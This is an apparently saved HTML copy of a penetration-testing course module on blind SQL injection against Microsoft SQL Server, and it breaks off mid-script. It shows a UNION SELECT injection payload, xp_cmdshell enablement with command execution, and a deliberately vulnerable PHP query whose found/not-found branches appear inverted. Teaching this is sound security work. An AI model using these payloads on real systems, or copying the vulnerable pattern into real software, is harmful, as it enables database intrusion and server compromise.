@@ -1,0 +1,1235 @@
+<!doctype html>
+<html lang="id" data-theme="dark">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="color-scheme" content="dark light">
+<title>Blind SQL Injection · HTB Academy Library</title>
+<meta name="description" content="SQL is a standardized language for interacting with relational databases . The five most common (as of Dec 15, 2022) are: 1. Oracle 2. MySQL 3. Microsoft SQL Server 4. PostgreSQL 5. IBM Db2 In this module, we will be…">
+<link rel="icon" href="../../assets/img/favicon.svg" type="image/svg+xml">
+<link rel="preload" href="../../assets/fonts/inter.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="preload" href="../../assets/fonts/space-grotesk.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="../../assets/css/main.css">
+<link rel="stylesheet" href="../../assets/css/components.css">
+<link rel="stylesheet" href="../../assets/css/pages.css">
+<link rel="stylesheet" href="../../assets/css/article.css">
+<link rel="stylesheet" href="../../assets/css/responsive.css">
+<script>
+try{var t=localStorage.getItem('htb-portal-theme');if(t==='light'||t==='dark')document.documentElement.dataset.theme=t}catch(e){}
+</script>
+</head>
+<body class="page-module" data-base="../../" data-page="module">
+<a class="skip-link" href="#main">Lewati ke konten</a>
+<div class="app">
+  <aside class="sidebar" id="sidebar" aria-label="Navigasi utama">
+    <div class="sidebar-inner">
+      <a class="brand" href="../../index.html" aria-label="HTB Academy Library, dashboard">
+        <span class="brand-mark"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3 5 6v5c0 4.4 2.9 8.2 7 10 4.1-1.8 7-5.6 7-10V6z"/><path d="m9 12 2 2 4-4"/></svg><span class="brand-prompt">&gt;_</span></span>
+        <span class="brand-text"><strong>HTB Academy</strong><small>Learning Library</small></span>
+      </a>
+      <nav class="nav-main"><a href="../../index.html"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><rect x="3" y="3" width="7" height="7"/><rect x="14" y="3" width="7" height="7"/><rect x="3" y="14" width="7" height="7"/><rect x="14" y="14" width="7" height="7"/></svg><span>Dashboard</span></a><a href="../../modules/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20"/></svg><span>Modul</span></a><a href="../../paths/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="6" cy="19" r="2"/><circle cx="18" cy="5" r="2"/><path d="M8 19h5a3 3 0 0 0 3-3V8"/><path d="M6 17V9a4 4 0 0 1 4-4h2"/></svg><span>Learning Path</span></a><a href="../../bookmarks/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg><span>Bookmark</span></a></nav>
+      <div class="side-section">
+        <div class="side-label">Kategori</div>
+        <div class="side-cats"><a class="side-cat" href="../../modules/?category=defensive"><span class="cat-dot cat-defensive"></span>Defensive</a><a class="side-cat" href="../../modules/?category=offensive"><span class="cat-dot cat-offensive"></span>Offensive</a><a class="side-cat" href="../../modules/?category=general"><span class="cat-dot cat-general"></span>General</a><a class="side-cat" href="../../modules/?category=purple"><span class="cat-dot cat-purple"></span>Purple</a></div>
+      </div>
+      <div class="side-section side-paths">
+        <div class="side-label">Learning path</div>
+        <a class="side-link" href="../../paths/">Lihat semua path <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M5 12h14"/><path d="m13 6 6 6-6 6"/></svg></a>
+      </div>
+      <div class="sidebar-foot">
+        <div class="side-actions">
+          <button class="icon-btn" type="button" data-theme-toggle aria-label="Ganti tema"><svg class="icon theme-moon" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M21 12.8A8.5 8.5 0 1 1 11.2 3a6.5 6.5 0 0 0 9.8 9.8z"/></svg><svg class="icon theme-sun" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4"/></svg></button>
+          <span class="local-badge"><span class="dot"></span> Bookmark tersimpan lokal</span>
+        </div>
+      </div>
+    </div>
+  </aside>
+  <div class="app-main">
+    <header class="topbar">
+      <button class="icon-btn menu-btn" type="button" data-menu-toggle aria-label="Buka navigasi" aria-controls="sidebar" aria-expanded="false"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 7h16"/><path d="M4 12h16"/><path d="M4 17h16"/></svg></button>
+      <div class="topbar-title">Blind SQL Injection</div>
+      <button class="search-trigger" type="button" data-search-open aria-label="Cari modul dan materi">
+        <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg><span>Cari modul atau materi…</span><kbd>Ctrl K</kbd>
+      </button>
+      <div class="topbar-right">
+        <button class="icon-btn" type="button" data-theme-toggle aria-label="Ganti tema"><svg class="icon theme-moon" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M21 12.8A8.5 8.5 0 1 1 11.2 3a6.5 6.5 0 0 0 9.8 9.8z"/></svg><svg class="icon theme-sun" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4"/></svg></button>
+      </div>
+    </header>
+    <main id="main" class="main">
+<nav class="breadcrumb"><a href="../../index.html">Dashboard</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><a href="../../modules/">Modul</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><a href="../../modules/?category=offensive">Offensive</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><span>Blind SQL Injection</span></nav>
+
+<header class="module-hero">
+  <div class="module-hero-main">
+    <div class="module-badges"><a class="badge cat-path" href="../../modules/?path=crest-cct-app-preparation">CREST CCT APP Preparation</a><a class="badge cat-path" href="../../modules/?path=crest-cct-inf-preparation">CREST CCT INF Preparation</a><a class="badge cat-path" href="../../modules/?path=crest-cpsa-crt-preparation">CREST CPSA-CRT Preparation</a></div>
+    <h1>Blind SQL Injection</h1>
+    <p class="module-summary">SQL is a standardized language for interacting with relational databases . The five most common (as of Dec 15, 2022) are: 1. Oracle 2. MySQL 3. Microsoft SQL Server 4. PostgreSQL 5. IBM Db2 In this module, we will be…</p>
+    <div class="module-meta">
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m12 2 9 5-9 5-9-5z"/><path d="m3 12 9 5 9-5"/><path d="m3 17 9 5 9-5"/></svg>16 bagian</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>±47 menit</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><rect x="3" y="3" width="18" height="18" rx="2"/><circle cx="8.5" cy="8.5" r="1.5"/><path d="m21 15-5-5L5 21"/></svg>41 gambar</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20"/></svg>10.394 kata</span>
+    </div>
+    <div class="module-actions">
+      <button class="btn btn-primary" type="button" data-bookmark="blind-sql-injection" aria-pressed="false"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg> <span>Bookmark</span></button>
+      <a class="btn btn-ghost" href="../../downloads/blind-sql-injection.md" download><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3v12"/><path d="m7 10 5 5 5-5"/><path d="M4 21h16"/></svg> Unduh .md</a>
+      <button class="btn btn-ghost" type="button" data-print><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 9V3h12v6"/><rect x="4" y="9" width="16" height="8" rx="2"/><path d="M6 17h12v4H6z"/></svg> Cetak</button>
+    </div>
+  </div>
+</header>
+
+<div class="reading-layout">
+  <article class="article" id="article">
+    <section class="lesson" id="section-1" data-section="1"><div class="lesson-kicker">Bagian 01</div><h1>Introduction to MSSQL/SQL Server<a class="anchor" href="#section-1" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><h2 id="section-1-h2-1" class="anchored">Introduction</h2>
+<p><code>SQL</code> is a <a href="https://en.wikipedia.org/wiki/SQL_syntax" target="_blank" rel="noopener noreferrer">standardized</a> language for interacting with <code>relational databases</code>. The five most common (as of <a href="https://db-engines.com/en/ranking/relational+dbms" target="_blank" rel="noopener noreferrer">Dec 15, 2022</a>) are:</p>
+<ol>
+<li><a href="https://www.oracle.com/database/" target="_blank" rel="noopener noreferrer">Oracle</a></li>
+<li><a href="https://www.mysql.com/" target="_blank" rel="noopener noreferrer">MySQL</a></li>
+<li><a href="https://www.microsoft.com/en-us/sql-server/" target="_blank" rel="noopener noreferrer">Microsoft SQL Server</a></li>
+<li><a href="https://www.postgresql.org/" target="_blank" rel="noopener noreferrer">PostgreSQL</a></li>
+<li><a href="https://www.ibm.com/products/db2" target="_blank" rel="noopener noreferrer">IBM Db2</a></li>
+</ol>
+<p>In this module, we will be focusing on <code>blind SQL injection</code> attacks using examples in <code>Microsoft SQL Server</code> (<code>MSSQL</code>). In addition to this, we will cover <code>MSSQL-specific</code> attacks. As SQL is standardized, the attacks taught in this module may be easily adapted to work against other relational databases.</p>
+<h2 id="section-1-h2-2" class="anchored">Interacting with MSSQL</h2>
+<p>Although we will be dealing with injection vulnerabilities through websites for the rest of this module, it is helpful to understand how to interact with <code>MSSQL/SQLServer</code> directly, be it through a command line or GUI application.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Note: As this is an advanced SQL module, it is expected that you already understand the basics of SQL and are comfortable building queries yourself.</p>
+    </div>
+</div>
+<h4>SQLCMD (Windows, Command Line)</h4>
+<p><a href="https://learn.microsoft.com/en-us/sql/tools/sqlcmd-utility?view=sql-server-ver16" target="_blank" rel="noopener noreferrer">SQLCMD</a> is a <code>command-line</code> tool for <code>Windows</code> developed by <code>Microsoft</code> for interacting with <code>MSSQL</code>.</p>
+<p>To connect to a <code>SQL Server</code> we can use the following syntax. In this case, we are connecting to the <code>bsqlintro</code> database on the server <code>SQL01</code> with the credentials <code>thomas:TopSecretPassword23!</code>. The last flag (<code>-W</code>) removes trailing spaces, which makes the output a bit easier to read.</p>
+<div class="code-block"><div class="code-head"><span>powershell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-powershell"><span class="hljs-built_in">PS</span> C:\htb&gt; sqlcmd <span class="hljs-literal">-S</span> <span class="hljs-string">'SQL01'</span> <span class="hljs-literal">-U</span> <span class="hljs-string">'thomas'</span> <span class="hljs-literal">-P</span> <span class="hljs-string">'TopSecretPassword23!'</span> <span class="hljs-literal">-d</span> bsqlintro <span class="hljs-literal">-W</span>
+<span class="hljs-number">1</span>&gt;
+</code></pre></div><p>To run SQL queries, simply enter them and type <code>GO</code> (which is the default <code>batch</code> separator) at the end to run. In this example we select all <code>table information</code>, and then the <code>top 5</code> posts from the <code>users</code> table joined with the <code>posts</code> table.</p>
+<div class="code-block"><div class="code-head"><span>powershell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-powershell"><span class="hljs-built_in">PS</span> C:\htb&gt; sqlcmd <span class="hljs-literal">-S</span> <span class="hljs-string">'SQL01'</span> <span class="hljs-literal">-U</span> <span class="hljs-string">'thomas'</span> <span class="hljs-literal">-P</span> <span class="hljs-string">'TopSecretPassword23!'</span> <span class="hljs-literal">-d</span> bsqlintro <span class="hljs-literal">-W</span>
+<span class="hljs-number">1</span>&gt; <span class="hljs-built_in">SELECT</span> *
+<span class="hljs-number">2</span>&gt; FROM INFORMATION_SCHEMA.TABLES;
+<span class="hljs-number">3</span>&gt; GO
+TABLE_CATALOG TABLE_SCHEMA TABLE_NAME TABLE_TYPE
+<span class="hljs-literal">-------------</span> <span class="hljs-literal">------------</span> <span class="hljs-literal">----------</span> <span class="hljs-literal">----------</span>
+bsqlintro dbo users BASE TABLE
+bsqlintro dbo posts BASE TABLE
+
+(<span class="hljs-number">2</span> rows affected)
+<span class="hljs-number">1</span>&gt; <span class="hljs-built_in">SELECT</span> TOP <span class="hljs-number">5</span> users.firstName, users.lastName, posts.title
+<span class="hljs-number">2</span>&gt; FROM users
+<span class="hljs-number">3</span>&gt; JOIN posts
+<span class="hljs-number">4</span>&gt; ON users.id=posts.authorId;
+<span class="hljs-number">5</span>&gt; GO
+firstName lastName title
+<span class="hljs-literal">---------</span> <span class="hljs-literal">--------</span> <span class="hljs-literal">-----</span>
+Edward Strong Voluptatem neque labore dolore velit ut.
+David Ladieu Etincidunt etincidunt adipisci sed consectetur.
+Natasha Ingham Aliquam quiquia velit non aliquam sed sit etincidunt.
+Jessica Fitzpatrick Dolor porro quiquia labore numquam numquam sit.
+Mary Evans Tempora sed velit consectetur labore consectetur.
+
+(<span class="hljs-number">5</span> rows affected)
+</code></pre></div><h4>Impacket-MSSQLClient (Linux, Command Line)</h4>
+<p><a href="https://github.com/fortra/impacket/blob/master/examples/mssqlclient.py" target="_blank" rel="noopener noreferrer">MSSQLClient.py</a> (or <code>impacket-mssqlclient</code>) is part of the <a href="https://github.com/fortra/impacket" target="_blank" rel="noopener noreferrer">Impacket</a> toolset which comes preinstalled on many security-related linux distributions. We can use it to interact with remote <code>MSSQL</code> without having to use Windows.</p>
+<p>The syntax to connect looks like this:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">impacket-mssqlclient thomas:'TopSecretPassword23!'@SQL01 -db bsqlintro
+</code></pre></div><p>We can run queries as usual:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">impacket-mssqlclient thomas:'TopSecretPassword23!'@SQL01 -db bsqlintro
+Impacket v0.10.0 - Copyright 2022 SecureAuth Corporation
+
+[*] Encryption required, switching to TLS
+[*] ENVCHANGE(DATABASE): Old Value: master, New Value: bsqlintro
+[*] ENVCHANGE(LANGUAGE): Old Value: , New Value: us_english
+[*] ENVCHANGE(PACKETSIZE): Old Value: 4096, New Value: 16192
+[*] INFO(SQL01): Line 1: Changed database context to 'bsqlintro'.
+[*] INFO(SQL01): Line 1: Changed language setting to us_english.
+[*] ACK: Result: 1 - Microsoft SQL Server (150 7208) 
+[!] Press help for extra shell commands
+<span class="hljs-meta prompt_">SQL&gt; </span><span class="language-bash">SELECT * FROM INFORMATION_SCHEMA.TABLES;</span>
+
+TABLE_CATALOG                                                          TABLE_SCHEMA                                                          TABLE_NAME                                                          TABLE_TYPE
+
+-----------------------------------------------------------   -----------------------------------------------------------   -----------------------------------------------------------   -----------------------------------------------------------
+
+bsqlintro                                                           dbo                                                               users                                                          b'BASE TABLE'   
+
+bsqlintro                                                           dbo                                                               posts                                                          b'BASE TABLE'   
+<span class="hljs-meta prompt_">
+
+SQL&gt; </span><span class="language-bash">SELECT TOP 5 users.firstName, users.lastName, posts.title FROM <span class="hljs-built_in">users</span> JOIN posts ON users.id=posts.authorId;</span>
+
+firstName                                                              lastName                                                              title
+
+-----------------------------------------------------------   -----------------------------------------------------------   -----------------------------------------------------------   
+
+b'Edward'                                                          b'Strong'                                                          b'Voluptatem neque labore dolore velit ut.'
+
+b'David'                                                           b'Ladieu'                                                          b'Etincidunt etincidunt adipisci sed consectetur.'
+
+b'Natasha'                                                         b'Ingham'                                                          b'Aliquam quiquia velit non aliquam sed sit etincidunt.'
+
+b'Jessica'                                                         b'Fitzpatrick'                                                     b'Dolor porro quiquia labore numquam numquam sit.'
+
+b'Mary'                                                            b'Evans'                                                           b'Tempora sed velit consectetur labore consectetur.'
+<span class="hljs-meta prompt_">
+SQL&gt; </span><span class="language-bash"><span class="hljs-built_in">exit</span></span>
+</code></pre></div><p>Since <code>MSSQLClient.py</code> is a pen-testing tool, it has a couple of features that help us when attacking <code>MSSQL</code> servers. For example, we can enable and use <code>xp_cmdshell</code> to run commands. We will cover this later on in the module.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">impacket-mssqlclient thomas:'TopSecretPassword23!'@SQL01 -db bsqlintro
+Impacket v0.10.0 - Copyright 2022 SecureAuth Corporation
+
+[*] Encryption required, switching to TLS
+[*] ENVCHANGE(DATABASE): Old Value: master, New Value: bsqlintro
+[*] ENVCHANGE(LANGUAGE): Old Value: , New Value: us_english
+[*] ENVCHANGE(PACKETSIZE): Old Value: 4096, New Value: 16192
+[*] INFO(SQL01): Line 1: Changed database context to 'bsqlintro'.
+[*] INFO(SQL01): Line 1: Changed language setting to us_english.
+[*] ACK: Result: 1 - Microsoft SQL Server (150 7208) 
+[!] Press help for extra shell commands
+<span class="hljs-meta prompt_">SQL&gt; </span><span class="language-bash">enable_xp_cmdshell</span>
+[*] INFO(SQL01): Line 185: Configuration option 'show advanced options' changed from 1 to 1. Run the RECONFIGURE statement to install.
+[*] INFO(SQL01): Line 185: Configuration option 'xp_cmdshell' changed from 1 to 1. Run the RECONFIGURE statement to install.
+<span class="hljs-meta prompt_">SQL&gt; </span><span class="language-bash">xp_cmdshell <span class="hljs-built_in">whoami</span></span>
+exitoutput                                                                             
+
+--------------------------------------------------------------------------------   
+
+NT SERVICE\mssqlserver
+
+NULL                                                                               
+<span class="hljs-meta prompt_">
+SQL&gt; </span><span class="language-bash"><span class="hljs-built_in">exit</span></span>
+</code></pre></div><h4>SQL Server Management Studio (Windows, GUI)</h4>
+<p><a href="https://learn.microsoft.com/en-us/sql/ssms/download-sql-server-management-studio-ssms?view=sql-server-ver16" target="_blank" rel="noopener noreferrer">SQL Server Management Studio</a> is a GUI tool developed by <code>Microsoft</code> for interacting with <code>MSSQL</code>. When launching the application we are prompted to connect to a server:</p>
+<p><img class="md-image" src="../../assets/media/50/508b44eb5244f0bc.webp" alt="SQL Server Management Studio login window with server type, name, authentication, login, and password fields." width="1121" height="654" loading="lazy" decoding="async" data-full="../../assets/media/50/508b44eb5244f0bc.webp" data-caption="SQL Server Management Studio login window with server type, name, authentication, login, and password fields."></p>
+<p>After connecting, we can view the databases in the server by opening the <code>Databases</code> folder.</p>
+<p><img class="md-image" src="../../assets/media/6e/6ebc320612df6328.webp" alt="SQL Server Management Studio with Object Explorer showing databases, including highlighted 'bsqlintro' database." width="715" height="365" loading="lazy" decoding="async" data-full="../../assets/media/6e/6ebc320612df6328.webp" data-caption="SQL Server Management Studio with Object Explorer showing databases, including highlighted 'bsqlintro' database."></p>
+<p>We can list the tables by opening the specific database, and then the <code>Tables</code> folder.</p>
+<p><img class="md-image" src="../../assets/media/50/50b2ea0be77d857b.webp" alt="SQL Server Management Studio with Object Explorer showing 'bsqlintro' database, highlighting 'dbo.posts' and 'dbo.users' tables." width="701" height="491" loading="lazy" decoding="async" data-full="../../assets/media/50/50b2ea0be77d857b.webp" data-caption="SQL Server Management Studio with Object Explorer showing 'bsqlintro' database, highlighting 'dbo.posts' and 'dbo.users' tables."></p>
+<p>To run queries on a database we can right-click and select <code>New Query</code>.</p>
+<p><img class="md-image" src="../../assets/media/9d/9d18ffa073bd7f1c.webp" alt="SQL Server Management Studio with Object Explorer showing context menu for 'bsqlintro' database, highlighting 'New Query' option." width="635" height="462" loading="lazy" decoding="async" data-full="../../assets/media/9d/9d18ffa073bd7f1c.webp" data-caption="SQL Server Management Studio with Object Explorer showing context menu for 'bsqlintro' database, highlighting 'New Query' option."></p>
+<p>We can enter queries into the new tab, and run by clicking <code>Execute</code>.</p>
+<p><img class="md-image" src="../../assets/media/ee/ee588f87e61ca93a.webp" alt="SQL Server Management Studio with query selecting top 5 users and post titles, showing results table. 'Execute' button highlighted." width="764" height="434" loading="lazy" decoding="async" data-full="../../assets/media/ee/ee588f87e61ca93a.webp" data-caption="SQL Server Management Studio with query selecting top 5 users and post titles, showing results table. 'Execute' button highlighted."></p>
+</div></section>
+<section class="lesson" id="section-2" data-section="2"><div class="lesson-kicker">Bagian 02</div><h1>Introduction to Blind SQL Injection<a class="anchor" href="#section-2" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><h2 id="section-2-h2-1" class="anchored">Introduction</h2>
+<p><code>Non-Blind SQL injection</code> is the typical "easy-to-exploit" SQL injection that you are likely familiar with. An example could be a vulnerable search feature that returns matching posts that you could exploit by injecting <code> UNION SELECT table_name,table_schema FROM information_schema.tables;--</code> to list all the tables in the database.</p>
+<p><code>Blind SQL injection</code> is a type of SQL injection where the attacker isn't returned the results of the relevant SQL query, and they must rely on differences in the page to infer the query results. An example of this could be a login form that does use our input in a database query but does not return the output to us.</p>
+<p>The two categories of <code>Blind SQL Injection</code> are:</p>
+<ul>
+<li><code>Boolean-based</code> a.k.a. <code>Content-based</code>, which is when the attacker looks for differences in the response (e.g. Response Length) to tell if the injected query returned <code>True</code> or <code>False</code>.</li>
+<li><code>Time-based</code>, which is when the attacker injects <code>sleep</code> commands into the query with different durations, and then checks the response time to indicate if a query is evaluated as <code>True</code> or <code>False</code>.</li>
+</ul>
+<p><code>Blind SQLi</code> can occur when developers don't properly sanitize user input before including it in a query, just like any other SQL injection. One thing worth noting is that all <code>time-based</code> techniques can be used in <code>boolean-based</code> SQL injections, however, the opposite is not possible.</p>
+<h2 id="section-2-h2-2" class="anchored">Example of Boolean-based SQLi</h2>
+<p>Here's an example of some <code>PHP</code> code that is vulnerable to a <code>boolean-based</code> SQL injection via the <code>email</code> POST parameter. Although the results of the SQL query are not returned, the server responds with either <code>Email found</code> or <code>Email not found</code> depending on if the query returned any rows or not. An attacker could abuse this to run arbitrary queries and check the response content to figure out if the query returned rows (<code>true</code>) or not (<code>false</code>).</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-meta">&lt;?php</span>
+...
+<span class="hljs-variable">$connectionInfo</span> = <span class="hljs-title function_ invoke__">Array</span>(<span class="hljs-string">"UID"</span> =&gt; <span class="hljs-string">"db_user"</span>, <span class="hljs-string">"PWD"</span> =&gt; <span class="hljs-string">"db_P@55w0rd#"</span>, <span class="hljs-string">"Database"</span> =&gt; <span class="hljs-string">"prod"</span>);
+<span class="hljs-variable">$conn</span> = <span class="hljs-title function_ invoke__">sqlsrv_connect</span>(<span class="hljs-string">"SQL05"</span>, <span class="hljs-variable">$connectionInfo</span>);
+<span class="hljs-variable">$sql</span> = <span class="hljs-string">"SELECT * FROM accounts WHERE email = '"</span> . <span class="hljs-variable">$_POST</span>[<span class="hljs-string">'email'</span>] . <span class="hljs-string">"'"</span>;
+<span class="hljs-variable">$stmt</span> = <span class="hljs-title function_ invoke__">sqlsrv_query</span>(<span class="hljs-variable">$conn</span>, <span class="hljs-variable">$sql</span>);
+<span class="hljs-variable">$row</span> = <span class="hljs-title function_ invoke__">sqlsrv_fetch_array</span>(<span class="hljs-variable">$stmt</span>, SQLSRV_FETCH_ASSOC);
+<span class="hljs-keyword">if</span> (<span class="hljs-variable">$row</span> === <span class="hljs-literal">null</span>) {
+    <span class="hljs-keyword">echo</span> <span class="hljs-string">"Email found"</span>;
+} <span class="hljs-keyword">else</span> {
+    <span class="hljs-keyword">echo</span> <span class="hljs-string">"Email not found"</span>;
+}
+...
+<span class="hljs-meta">?&gt;</span>
+</code></pre></div><h2 id="section-2-h2-3" class="anchored">Conclusion</h2>
+<p>Up to this point, we've introduced <code>MSSQL</code> and the two types of <code>Blind SQL injection</code>. The best way to learn is to practice, so in the next two chapters we will cover custom examples of <code>boolean-based</code> and <code>time-based</code> SQL injections, and how to exploit them by writing custom scripts.</p>
+</div></section>
+<section class="lesson" id="section-3" data-section="3"><div class="lesson-kicker">Bagian 03</div><h1>Identifying Boolean-based SQLi<a class="anchor" href="#section-3" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Note:</b> You can start the VM found in the question at the end of the next section for the module's practice web apps.</p>
+    </div>
+</div>
+<h2 id="section-3-h2-1" class="anchored">Scenario</h2>
+<p>We have been contracted by <code>Aunt Maria's Donuts</code> to conduct a vulnerability assessment of their business website. We were not given any user credentials, as they wish for the test to simulate an external attacker as closely as possible.</p>
+<p><img class="md-image" src="../../assets/media/ed/ed227628ff94f6c4.webp" alt="Aunt Maria's Donuts page featuring Maria Pavelova's story, an image of a smiling baker, and various donut photos." width="992" height="758" loading="lazy" decoding="async" data-full="../../assets/media/ed/ed227628ff94f6c4.webp" data-caption="Aunt Maria's Donuts page featuring Maria Pavelova's story, an image of a smiling baker, and various donut photos."></p>
+<p>After taking a quick tour of the home page, we move to the registration page to see if creating a user will gain us any additional access.</p>
+<p><img class="md-image" src="../../assets/media/e7/e706e9cdc3c8af56.webp" alt="Sign-up page for Aunt Maria's Donuts with fields for username, password, repeat password, and 'Create Account' button." width="992" height="725" loading="lazy" decoding="async" data-full="../../assets/media/e7/e706e9cdc3c8af56.webp" data-caption="Sign-up page for Aunt Maria's Donuts with fields for username, password, repeat password, and 'Create Account' button."></p>
+<p>After entering a username we notice the text <code>The username 'moody' is available</code> pop up underneath the field. This suggests that the database might've been queried to check if the username entered already exists or not, so this is worth checking out.</p>
+<p><img class="md-image" src="../../assets/media/30/309b6b7482f522ea.webp" alt="Sign-up page for Aunt Maria's Donuts with username 'moody' available, password fields, and 'Create Account' button." width="987" height="432" loading="lazy" decoding="async" data-full="../../assets/media/30/309b6b7482f522ea.webp" data-caption="Sign-up page for Aunt Maria's Donuts with username 'moody' available, password fields, and 'Create Account' button."></p>
+<h2 id="section-3-h2-2" class="anchored">Investigating the 'Username Availability' Check</h2>
+<p>Taking a look at the source code of <code>signup.php</code>, we can see that <code>usernameInput</code> calls <code>checkUsername()</code> on the <a href="https://www.w3schools.com/jsref/event_onfocusout.asp" target="_blank" rel="noopener noreferrer">onfocusout</a> event, which occurs when the user shifts focus away from the username field.</p>
+<p><img class="md-image" src="../../assets/media/ca/ca4ee4872bd6982e.webp" alt="HTML form code with fields for username, password, and repeat password. 'onfocusout' event for username input highlighted." width="995" height="229" loading="lazy" decoding="async" data-full="../../assets/media/ca/ca4ee4872bd6982e.webp" data-caption="HTML form code with fields for username, password, and repeat password. 'onfocusout' event for username input highlighted."></p>
+<p>A bit further down in the source code we can see a reference to <code>static/js/signup.js</code>.</p>
+<p><img class="md-image" src="../../assets/media/4f/4f5f2e60a9f19d42.webp" alt="HTML code with form submission button and script sources. 'signup.js' script source highlighted." width="989" height="199" loading="lazy" decoding="async" data-full="../../assets/media/4f/4f5f2e60a9f19d42.webp" data-caption="HTML code with form submission button and script sources. 'signup.js' script source highlighted."></p>
+<p>Taking a closer look at this script, we can see the definition of the <code>checkUsername()</code> function.</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript"><span class="hljs-keyword">function</span> <span class="hljs-title function_">checkUsername</span>(<span class="hljs-params"></span>) {
+    <span class="hljs-keyword">var</span> xhr = <span class="hljs-keyword">new</span> <span class="hljs-title class_">XMLHttpRequest</span>();
+    xhr.<span class="hljs-property">onreadystatechange</span> = <span class="hljs-keyword">function</span>(<span class="hljs-params"></span>) {
+        <span class="hljs-keyword">if</span> (<span class="hljs-variable language_">this</span>.<span class="hljs-property">readyState</span> == <span class="hljs-number">4</span> &amp;&amp; <span class="hljs-variable language_">this</span>.<span class="hljs-property">status</span> == <span class="hljs-number">200</span>) {
+            <span class="hljs-keyword">var</span> json = <span class="hljs-title class_">JSON</span>.<span class="hljs-title function_">parse</span>(xhr.<span class="hljs-property">responseText</span>);
+            <span class="hljs-keyword">var</span> username = <span class="hljs-variable language_">document</span>.<span class="hljs-title function_">getElementById</span>(<span class="hljs-string">"usernameInput"</span>).<span class="hljs-property">value</span>;
+            username = username.<span class="hljs-title function_">replace</span>(<span class="hljs-regexp">/&amp;/g</span>, <span class="hljs-string">'&amp;amp;'</span>).<span class="hljs-title function_">replace</span>(<span class="hljs-regexp">/&lt;/g</span>, <span class="hljs-string">'&amp;lt;'</span>).<span class="hljs-title function_">replace</span>(<span class="hljs-regexp">/&gt;/g</span>, <span class="hljs-string">'&amp;gt;'</span>).<span class="hljs-title function_">replace</span>(<span class="hljs-regexp">/"/g</span>, <span class="hljs-string">'&amp;quot;'</span>);
+            <span class="hljs-keyword">var</span> usernameHelp = <span class="hljs-variable language_">document</span>.<span class="hljs-title function_">getElementById</span>(<span class="hljs-string">"usernameHelp"</span>);
+            
+            <span class="hljs-keyword">if</span> (json[<span class="hljs-string">'status'</span>] === <span class="hljs-string">'available'</span>) {
